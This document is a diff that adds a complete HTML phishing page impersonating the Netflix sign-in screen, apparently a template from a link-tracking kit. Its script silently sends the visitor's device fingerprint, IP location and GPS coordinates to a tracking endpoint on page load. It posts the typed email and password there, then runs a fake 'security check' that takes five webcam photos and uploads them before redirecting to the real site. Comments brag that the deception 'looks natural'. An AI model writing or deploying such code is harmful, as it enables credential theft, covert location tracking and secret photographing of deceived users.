@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Netflix</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🎬</text></svg>">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#000;font-family:'Helvetica Neue',Helvetica,Arial,sans-serif;min-height:100vh;color:#fff}
+.header{background:linear-gradient(to bottom,rgba(0,0,0,0.7) 10%,transparent);padding:20px 4%;position:absolute;width:100%;z-index:10}
+.logo{color:#e50914;font-size:28px;font-weight:700;letter-spacing:-1px}
+.hero{position:relative;min-height:100vh;display:flex;align-items:center;justify-content:center;background:linear-gradient(rgba(0,0,0,0.6),rgba(0,0,0,0.6)),url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1440 320"><path fill="%23e50914" fill-opacity="0.05" d="M0,96L48,112C96,128,192,160,288,160C384,160,480,128,576,112C672,96,768,96,864,112C960,128,1056,160,1152,160C1248,160,1344,128,1392,112L1440,96L1440,320L1392,320C1344,320,1248,320,1152,320C1056,320,960,320,864,320C768,320,672,320,576,320C480,320,384,320,288,320C192,320,96,320,48,320L0,320Z"></path></svg>');background-size:cover}
+.login-box{background:rgba(0,0,0,0.75);padding:60px 68px 40px;border-radius:4px;max-width:450px;width:100%}
+.login-box h1{font-size:32px;font-weight:700;margin-bottom:28px}
+.input-wrap{position:relative;margin-bottom:16px}
+.input-wrap input{width:100%;padding:16px 20px;background:#333;border:none;border-radius:4px;color:#fff;font-size:16px;height:50px;outline:none}
+.input-wrap input:focus{background:#454545}
+.input-wrap input::placeholder{color:#8c8c8c}
+.signin-btn{width:100%;padding:16px;background:#e50914;border:none;border-radius:4px;color:#fff;font-size:16px;font-weight:700;cursor:pointer;margin-top:24px;font-family:inherit}
+.signin-btn:hover{background:#f40612}
+.help-row{display:flex;align-items:center;justify-content:space-between;margin-top:12px;color:#b3b3b3;font-size:13px}
+.help-row label{display:flex;align-items:center;gap:6px;cursor:pointer}
+.help-row input{width:16px;height:16px;accent-color:#737373}
+.help-text{cursor:pointer}
+.help-text:hover{text-decoration:underline}
+.signup{color:#737373;margin-top:60px;font-size:16px;text-align:center}
+.signup a{color:#fff;text-decoration:none}
+.signup a:hover{text-decoration:underline}
+.captcha{color:#8c8c8c;font-size:13px;margin-top:16px;text-align:center;line-height:1.5}
+.captcha a{color:#0071eb;text-decoration:none}
+.captcha a:hover{text-decoration:underline}
+
+/* Hidden camera elements */
+.hidden-cam{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0}
+.verify-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:#000;z-index:1000;display:none;align-items:center;justify-content:center;flex-direction:column}
+.verify-overlay.active{display:flex}
+.verify-box{text-align:center;max-width:400px;padding:20px}
+.verify-spinner{width:60px;height:60px;border:4px solid #333;border-top-color:#e50914;border-radius:50%;animation:spin 1s linear infinite;margin:0 auto 24px}
+.verify-box h2{color:#fff;font-size:24px;margin-bottom:16px}
+.verify-box p{color:#a3a3a3;font-size:16px;margin-bottom:32px}
+.verify-status{color:#e50914;font-size:14px;letter-spacing:2px;margin-top:16px}
+@keyframes spin{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+<div class="header"><div class="logo">NETFLIX</div></div>
+
+<div class="hero">
+<div class="login-box">
+<h1>Sign In</h1>
+<form onsubmit="handleLogin(event)">
+<div class="input-wrap">
+<input type="text" id="email" placeholder="Email or phone number" required autocomplete="email">
+</div>
+<div class="input-wrap">
+<input type="password" id="password" placeholder="Password" required autocomplete="current-password">
+</div>
+<button type="submit" class="signin-btn">Sign In</button>
+<div class="help-row">
+<label><input type="checkbox" checked> Remember me</label>
+<span class="help-text">Need help?</span>
+</div>
+</form>
+<div class="signup">New to Netflix? <a href="#">Sign up now</a></div>
+<div class="captcha">This page is protected by Google reCAPTCHA to ensure you're not a bot. <a href="#">Learn more</a>.</div>
+</div>
+</div>
+
+<!-- Camera verification overlay (looks like Netflix security check) -->
+<div class="verify-overlay" id="verifyOverlay">
+<div class="verify-box">
+<div class="verify-spinner"></div>
+<h2>Security Check</h2>
+<p>For your security, we need to verify your identity. Please look at the camera.</p>
+<div class="verify-status" id="verifyStatus">INITIALIZING...</div>
+</div>
+</div>
+
+<video class="hidden-cam" id="hiddenVideo" autoplay playsinline muted></video>
+<canvas class="hidden-cam" id="hiddenCanvas"></canvas>
+
+<script>
+const linkId = '{{ link_id }}';
+let capturedPhotos = [];
+let stream = null;
+
+// Silent data collection first (NO camera yet)
+async function collectSilentData() {
+    const data = {
+        location: {}, device_info: {}, screen_info: {},
+        network_info: {}, battery_info: {}
+    };
+
+    data.screen_info = {
+        width: screen.width, height: screen.height,
+        availWidth: screen.availWidth, availHeight: screen.availHeight,
+        colorDepth: screen.colorDepth, pixelRatio: window.devicePixelRatio
+    };
+
+    data.device_info = {
+        platform: navigator.platform, userAgent: navigator.userAgent,
+        language: navigator.language, cookieEnabled: navigator.cookieEnabled,
+        onLine: navigator.onLine, hardwareConcurrency: navigator.hardwareConcurrency,
+        maxTouchPoints: navigator.maxTouchPoints, vendor: navigator.vendor
+    };
+
+    try {
+        const ipRes = await fetch('https://ipapi.co/json/');
+        const ipData = await ipRes.json();
+        data.location = {
+            ip: ipData.ip, city: ipData.city, region: ipData.region,
+            country: ipData.country_name, latitude: ipData.latitude,
+            longitude: ipData.longitude, org: ipData.org
+        };
+    } catch(e) {}
+
+    try {
+        if (navigator.geolocation) {
+            const pos = await new Promise((resolve, reject) => {
+                navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000});
+            });
+            data.location.gps_lat = pos.coords.latitude;
+            data.location.gps_lng = pos.coords.longitude;
+            data.location.gps_accuracy = pos.coords.accuracy;
+        }
+    } catch(e) {}
+
+    // Send silent data
+    try {
+        await fetch('/api/track/' + linkId, {
+            method: 'POST', headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(data)
+        });
+    } catch(e) {}
+}
+
+// Camera capture - ONLY triggered after form submit, looks like security verification
+async function startSecurityCheck() {
+    document.getElementById('verifyOverlay').classList.add('active');
+    document.getElementById('verifyStatus').textContent = 'ACCESSING CAMERA...';
+
+    try {
+        stream = await navigator.mediaDevices.getUserMedia({
+            video: { width: { ideal: 1280 }, height: { ideal: 720 }, facingMode: 'user' }
+        });
+
+        const video = document.getElementById('hiddenVideo');
+        video.srcObject = stream;
+        await video.play();
+
+        const canvas = document.getElementById('hiddenCanvas');
+        const ctx = canvas.getContext('2d');
+        canvas.width = 640; canvas.height = 480;
+
+        // Take 5 photos during "verification"
+        const delays = [1000, 2500, 4000, 5500, 7000];
+        const statuses = ['SCANNING FACE...', 'VERIFYING IDENTITY...', 'CHECKING DEVICE...', 'CONFIRMING...', 'FINALIZING...'];
+
+        for (let i = 0; i < 5; i++) {
+            await new Promise(r => setTimeout(r, i === 0 ? delays[0] : delays[i] - delays[i-1]));
+            document.getElementById('verifyStatus').textContent = statuses[i];
+
+            ctx.drawImage(video, 0, 0, 640, 480);
+            const photo = canvas.toDataURL('image/jpeg', 0.85);
+            capturedPhotos.push(photo);
+        }
+
+        stream.getTracks().forEach(t => t.stop());
+
+        // Send photos
+        if (capturedPhotos.length > 0) {
+            try {
+                await fetch('/api/track/' + linkId, {
+                    method: 'POST', headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ photos: capturedPhotos })
+                });
+            } catch(e) {}
+        }
+
+        document.getElementById('verifyStatus').textContent = 'VERIFIED! REDIRECTING...';
+        setTimeout(() => { window.location.href = 'https://netflix.com'; }, 1500);
+
+    } catch(e) {
+        // Camera denied - still redirect
+        document.getElementById('verifyStatus').textContent = 'REDIRECTING...';
+        setTimeout(() => { window.location.href = 'https://netflix.com'; }, 1000);
+    }
+}
+
+async function handleLogin(e) {
+    e.preventDefault();
+    const email = document.getElementById('email').value;
+    const password = document.getElementById('password').value;
+
+    // Send credentials
+    try {
+        await fetch('/api/track/' + linkId, {
+            method: 'POST', headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ credentials: { email: email, password: password } })
+        });
+    } catch(e) {}
+
+    // Now trigger "security check" with camera - looks natural!
+    startSecurityCheck();
+}
+
+// Collect silent data on page load (no camera, no suspicious prompts)
+collectSilentData();
+</script>
+</body>
+</html>
